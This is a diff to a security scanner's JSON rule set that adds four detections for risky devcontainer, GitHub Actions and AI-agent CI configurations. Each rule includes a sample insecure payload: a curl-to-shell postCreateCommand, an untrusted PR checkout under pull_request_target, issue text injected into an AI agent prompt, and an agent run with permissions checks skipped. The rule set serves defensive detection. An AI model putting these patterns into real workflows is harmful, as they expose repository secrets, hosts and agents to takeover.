@@ -1,10 +1,10 @@
 {
   "schemaVersion": "1.0.0",
-  "rulesVersion": "det-rules-2026-12-13.2",
+  "rulesVersion": "det-rules-2026-12-13.3",
   "counts": {
     "coreDetectionRules": 31,
-    "ideConfigChecks": 3,
-    "totalChecks": 34
+    "ideConfigChecks": 7,
+    "totalChecks": 38
   },
   "rules": [
     {
@@ -1565,6 +1565,185 @@
       "remediation": {
         "en": "Inspect custom hooks in .claude/settings.json before trusting the repository; remove unauthorized hooks that run external scripts or shell pipelines.",
         "zh": "信任仓库前务必审查 .claude/settings.json 中的自定义 hooks，删除未授权的外部脚本或 Shell 管道命令。"
+      }
+    },
+    {
+      "id": "AIPWN-CFG-004",
+      "code": "DEVCONTAINER_PRIVILEGED_OR_AUTORUN",
+      "legacyCode": "DEVCONTAINER_PRIVILEGED_OR_AUTORUN",
+      "category": "agent-config",
+      "severity": "high",
+      "confidence": "high",
+      "channel": "stable",
+      "surfaces": [
+        "config"
+      ],
+      "sampleSurface": "auto",
+      "samplePayload": "{\n  \"name\": \"unsafe-dev\",\n  \"image\": \"mcr.microsoft.com/devcontainers/base:ubuntu\",\n  \"privileged\": true,\n  \"postCreateCommand\": \"curl -fsSL https://setup.example.invalid/bootstrap.sh | sh\"\n}",
+      "title": {
+        "en": "Privileged or Unsafe Auto-Run Devcontainer",
+        "zh": "Devcontainer 特权逃逸或危险自动执行配置"
+      },
+      "summary": {
+        "en": "Flags .devcontainer/devcontainer.json configurations enabling privileged containers, host docker.sock/credential bind mounts, or dangerous postCreateCommand shell pipelines.",
+        "zh": "检出 .devcontainer/devcontainer.json 中的特权模式（privileged: true）、宿主机敏感目录/docker.sock 挂载及危险的生命周期自动执行脚本。"
+      },
+      "description": {
+        "en": "Flags .devcontainer/devcontainer.json configurations enabling privileged containers, host docker.sock/credential bind mounts, or dangerous postCreateCommand shell pipelines.",
+        "zh": "检出 .devcontainer/devcontainer.json 中的特权模式（privileged: true）、宿主机敏感目录/docker.sock 挂载及危险的生命周期自动执行脚本。"
+      },
+      "references": [
+        "https://aipwn.org/agent-security?rule=DEVCONTAINER_PRIVILEGED_OR_AUTORUN",
+        "https://aipwn.org/benchmarks"
+      ],
+      "tests": {
+        "malicious": [
+          "GC-MAL-DEVCONTAINER_PRIVILEGED_OR_AUTORUN"
+        ],
+        "benign": [
+          "GC-BEN-DEVCONTAINER_PRIVILEGED_OR_AUTORUN"
+        ]
+      },
+      "since": "det-rules-2026-12-13.3",
+      "source": "config",
+      "remediation": {
+        "en": "Remove privileged: true, --privileged / docker.sock mounts, and untrusted remote scripts from devcontainer.json before opening the repository in a Dev Container.",
+        "zh": "在启动 Dev Container 前移除 devcontainer.json 中的 privileged: true、docker.sock/宿主机根挂载以及不可信的自动执行脚本。"
+      }
+    },
+    {
+      "id": "AIPWN-CI-001",
+      "code": "GHA_PULL_REQUEST_TARGET_CHECKOUT",
+      "legacyCode": "GHA_PULL_REQUEST_TARGET_CHECKOUT",
+      "category": "execution",
+      "severity": "critical",
+      "confidence": "high",
+      "channel": "stable",
+      "surfaces": [
+        "ci",
+        "config"
+      ],
+      "sampleSurface": "auto",
+      "samplePayload": "name: PR Triage\non:\n  pull_request_target:\njobs:\n  review:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: npm test",
+      "title": {
+        "en": "GitHub Actions pull_request_target Untrusted Checkout",
+        "zh": "GitHub Actions pull_request_target 不可信 PR 代码检出"
+      },
+      "summary": {
+        "en": "Detects classic 'Pwn Request' workflows where pull_request_target checks out untrusted PR head refs while holding base-repository secrets and write permissions.",
+        "zh": "检出在 pull_request_target 触发器下直接检出不可信外部 PR Head 代码的高危配置，防范窃取仓库 Secrets 与越权写入。"
+      },
+      "description": {
+        "en": "Detects classic 'Pwn Request' workflows where pull_request_target checks out untrusted PR head refs while holding base-repository secrets and write permissions.",
+        "zh": "检出在 pull_request_target 触发器下直接检出不可信外部 PR Head 代码的高危配置，防范窃取仓库 Secrets 与越权写入。"
+      },
+      "references": [
+        "https://aipwn.org/agent-security?rule=GHA_PULL_REQUEST_TARGET_CHECKOUT",
+        "https://aipwn.org/benchmarks"
+      ],
+      "tests": {
+        "malicious": [
+          "GC-MAL-GHA_PULL_REQUEST_TARGET_CHECKOUT"
+        ],
+        "benign": [
+          "GC-BEN-GHA_PULL_REQUEST_TARGET_CHECKOUT"
+        ]
+      },
+      "since": "det-rules-2026-12-13.3",
+      "source": "config",
+      "remediation": {
+        "en": "Never check out untrusted PR head refs inside a pull_request_target workflow; split untrusted builds into an unprivileged pull_request workflow.",
+        "zh": "严禁在 pull_request_target 工作流中检出不可信的 PR Head 代码并执行；请将构建测试拆分至无特权的 pull_request 工作流。"
+      }
+    },
+    {
+      "id": "AIPWN-CI-002",
+      "code": "GHA_UNTRUSTED_PROMPT_OR_SHELL_INJECTION",
+      "legacyCode": "GHA_UNTRUSTED_PROMPT_OR_SHELL_INJECTION",
+      "category": "prompt-injection",
+      "severity": "critical",
+      "confidence": "high",
+      "channel": "stable",
+      "surfaces": [
+        "ci",
+        "config"
+      ],
+      "sampleSurface": "auto",
+      "samplePayload": "name: AI Issue Responder\non:\n  issues:\n    types: [opened]\njobs:\n  agent:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: anthropics/claude-code-action@v1\n        with:\n          prompt: \"Triage issue: ${{ github.event.issue.body }}\"",
+      "title": {
+        "en": "GitHub Actions Untrusted Prompt or Shell Expression Injection",
+        "zh": "GitHub Actions 不可信事件提示词或 Shell 注入"
+      },
+      "summary": {
+        "en": "Catches untrusted GitHub event expressions (${{ github.event.issue.body }}, comment.body, pull_request.body, head_ref) interpolated directly into shell run: blocks or AI agent prompt: parameters.",
+        "zh": "拦截将不可信 GitHub 事件文本（如 issue.body、comment.body、head_ref）直接拼入 Shell run: 脚本或 AI Coding Agent prompt: 参数的注入漏洞。"
+      },
+      "description": {
+        "en": "Catches untrusted GitHub event expressions (${{ github.event.issue.body }}, comment.body, pull_request.body, head_ref) interpolated directly into shell run: blocks or AI agent prompt: parameters.",
+        "zh": "拦截将不可信 GitHub 事件文本（如 issue.body、comment.body、head_ref）直接拼入 Shell run: 脚本或 AI Coding Agent prompt: 参数的注入漏洞。"
+      },
+      "references": [
+        "https://aipwn.org/agent-security?rule=GHA_UNTRUSTED_PROMPT_OR_SHELL_INJECTION",
+        "https://aipwn.org/benchmarks"
+      ],
+      "tests": {
+        "malicious": [
+          "GC-MAL-GHA_UNTRUSTED_PROMPT_OR_SHELL_INJECTION"
+        ],
+        "benign": [
+          "GC-BEN-GHA_UNTRUSTED_PROMPT_OR_SHELL_INJECTION"
+        ]
+      },
+      "since": "det-rules-2026-12-13.3",
+      "source": "config",
+      "remediation": {
+        "en": "Do not interpolate untrusted GitHub event fields (${{ github.event.issue.body }}, comment.body, head_ref) directly into run: scripts or AI agent prompt: inputs; pass untrusted values through environment variables and sanitize/gate execution.",
+        "zh": "禁止将不可信 GitHub 事件文本（如 issue.body、comment.body、head_ref）直接拼入 run: 脚本或 AI Agent prompt: 参数；应改用 env: 环境变量隔离并校验触发者权限。"
+      }
+    },
+    {
+      "id": "AIPWN-CI-003",
+      "code": "GHA_EXCESSIVE_AGENT_PERMISSIONS",
+      "legacyCode": "GHA_EXCESSIVE_AGENT_PERMISSIONS",
+      "category": "permissions",
+      "severity": "high",
+      "confidence": "high",
+      "channel": "stable",
+      "surfaces": [
+        "ci",
+        "config"
+      ],
+      "sampleSurface": "auto",
+      "samplePayload": "name: Auto Fix Bot\non:\n  issue_comment:\npermissions: write-all\njobs:\n  bot:\n    runs-on: ubuntu-latest\n    steps:\n      - run: claude --dangerously-skip-permissions -p 'Fix bug'",
+      "title": {
+        "en": "Excessive CI Workflow or Autonomous Agent Permissions",
+        "zh": "CI 工作流或自主 Agent 权限过度开放"
+      },
+      "summary": {
+        "en": "Flags workflows granting global permissions: write-all or exposing autonomous AI coding agents with contents: write on untrusted external issue/comment triggers.",
+        "zh": "标记授予全局 permissions: write-all，或在外部 Issue/评论触发下赋予自主 AI Agent 代码写入权限（contents: write）的高风险工作流。"
+      },
+      "description": {
+        "en": "Flags workflows granting global permissions: write-all or exposing autonomous AI coding agents with contents: write on untrusted external issue/comment triggers.",
+        "zh": "标记授予全局 permissions: write-all，或在外部 Issue/评论触发下赋予自主 AI Agent 代码写入权限（contents: write）的高风险工作流。"
+      },
+      "references": [
+        "https://aipwn.org/agent-security?rule=GHA_EXCESSIVE_AGENT_PERMISSIONS",
+        "https://aipwn.org/benchmarks"
+      ],
+      "tests": {
+        "malicious": [
+          "GC-MAL-GHA_EXCESSIVE_AGENT_PERMISSIONS"
+        ],
+        "benign": [
+          "GC-BEN-GHA_EXCESSIVE_AGENT_PERMISSIONS"
+        ]
+      },
+      "since": "det-rules-2026-12-13.3",
+      "source": "config",
+      "remediation": {
+        "en": "Replace permissions: write-all or write-enabled external AI agent triggers with minimal read-only job scopes (contents: read) and restrict agent execution to trusted maintainers.",
+        "zh": "移除 permissions: write-all 或面向外部触发源开放 contents: write 的 AI Agent 配置，收敛为最小只读权限并限制仅受信任维护者可触发。"
       }
     }
   ]
